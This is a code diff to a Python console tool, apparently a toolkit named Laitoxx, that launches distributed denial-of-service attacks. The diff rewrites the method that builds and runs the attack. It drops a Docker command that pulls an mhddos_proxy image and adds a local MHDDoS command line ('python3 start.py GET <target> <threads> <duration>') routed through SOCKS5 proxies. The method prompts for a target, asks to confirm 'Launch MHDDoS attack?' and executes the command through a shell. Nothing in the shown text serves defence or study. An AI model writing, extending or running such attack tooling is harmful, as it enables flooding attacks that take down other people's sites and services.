@@ -967,11 +967,11 @@ class ConsoleApp:
                 console.print(f"[red]Error: {e}[/red]")
 
     def _mhddos_proxy(self) -> None:
-        """Run mhddos_proxy via Docker using distributed proxy nodes."""
+        """Run MHDDoS via Python using distributed proxy nodes."""
         console.clear()
-        console.print(Rule("[bold cyan]mhddos_proxy — Distributed DDoS (Docker)[/bold cyan]"))
+        console.print(Rule("[bold cyan]mhddos_proxy — Distributed DDoS (Python)[/bold cyan]"))
         console.print()
-        console.print("[dim]Traffic comes from external proxy coordinators — your VPS only sends commands.[/dim]")
+        console.print("[dim]Traffic comes from distributed proxy coordinators worldwide.[/dim]")
         console.print()
 
         result = self._ask_target()
@@ -985,50 +985,51 @@ class ConsoleApp:
         duration = clamp(IntPrompt.ask("[bold]Duration[/bold] (sec)", default=s["default_duration"]), 1, s["max_duration"])
         threads  = clamp(IntPrompt.ask("[bold]Threads[/bold]",        default=s["default_threads"]),  1, s["max_threads"])
 
-        # Build proxy list argument
+        # Build proxy file path
         proxy_file = os.path.join(os.path.dirname(os.path.abspath(__file__)),
                                    "..", "..", ".config", "proxies.json")
         proxy_path = os.path.normpath(proxy_file)
         proxies_count = len(self.proxies)
         if not self.proxies:
-            console.print("[yellow]⚠ No proxies configured — using mhddos_proxy built-in proxy pool[/yellow]")
+            console.print("[yellow]⚠ No proxies — MHDDoS will use built-in proxy pool[/yellow]")
             proxy_arg = ""
         else:
-            console.print(f"[green]Using {proxies_count} proxies from Laitoxx proxy list[/green]")
-            proxy_arg = f"--proxies {proxy_path}"
+            console.print(f"[green]Using {proxies_count} proxies from Laitoxx list[/green]")
+            proxy_arg = f"socks5 {proxy_path}"
+
+        # Build target URL for MHDDoS
+        if ttype == "domain":
+            target_url = f"https://{target}"
+        else:
+            target_url = f"tcp://{target}:{port}"
 
         console.print()
-        console.print(f"[bold]Launching mhddos_proxy → {target}:{port}[/bold]")
+        console.print(f"[bold]Launching MHDDoS → {target}:{port}[/bold]")
         console.print(f"duration={duration}s threads={threads} proxies={proxies_count}")
         console.print()
 
-        docker_cmd = (
-            f"docker run --rm --pull always "
-            f"ghcr.io/porthole-ascend-cinnamon/mhddos_proxy "
-            f"tcp://{target}:{port} "
-            f"-t {threads} "
-            f"--http-methods GET POST STRESS "
-            f"{proxy_arg} "
-            f"--debug"
+        mhddos_cmd = (
+            f"cd /root/MHDDoS && python3 start.py "
+            f"GET {target_url} {threads} {duration} {proxy_arg}"
         )
 
         console.print(Panel(
-            f"[bold]Docker command:[/bold]\n\n"
-            f"  [cyan]{docker_cmd}[/cyan]\n\n"
-            f"[dim]Your VPS only sends coordination commands — attack traffic comes from external proxy nodes worldwide.[/dim]",
-            title="[bold]mhddos_proxy Configuration[/bold]",
+            f"[bold]Command:[/bold]\n\n"
+            f"  [cyan]{mhddos_cmd}[/cyan]\n\n"
+            f"[dim]Traffic distributed across proxy coordinators worldwide.[/dim]",
+            title="[bold]MHDDoS Configuration[/bold]",
             border_style="cyan", expand=False,
         ))
 
-        if not Confirm.ask("[yellow]Launch mhddos_proxy attack?[/yellow]", default=True):
+        if not Confirm.ask("[yellow]Launch MHDDoS attack?[/yellow]", default=True):
             _safe_ask("[dim]Press Enter to return[/dim]", default="")
             return
 
         try:
             console.print()
-            console.print("[bold green]Running mhddos_proxy (Ctrl+C to stop)...[/bold green]")
+            console.print("[bold green]Running MHDDoS (Ctrl+C to stop)...[/bold green]")
             process = subprocess.Popen(
-                docker_cmd, shell=True,
+                mhddos_cmd, shell=True,
                 stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
                 text=True, bufsize=1
             )
@@ -1036,10 +1037,10 @@ class ConsoleApp:
                 console.print(line.rstrip())
             process.wait()
             console.print()
-            console.print("[bold green]✓ mhddos_proxy attack finished[/bold green]")
+            console.print("[bold green]✓ MHDDoS attack finished[/bold green]")
         except KeyboardInterrupt:
             console.print()
-            console.print("[yellow]Stopping mhddos_proxy...[/yellow]")
+            console.print("[yellow]Stopping MHDDoS...[/yellow]")
             process.terminate()
             try:
                 process.wait(timeout=5)
@@ -1047,7 +1048,7 @@ class ConsoleApp:
                 process.kill()
             console.print("[yellow]Stopped[/yellow]")
         except FileNotFoundError:
-            console.print("[red]✗ Docker not found. Install: apt-get install docker.io[/red]")
+            console.print("[red]✗ MHDDoS not found at /root/MHDDoS/start.py[/red]")
         except Exception as e:
             console.print(f"[red]✗ Error: {e}[/red]")
 
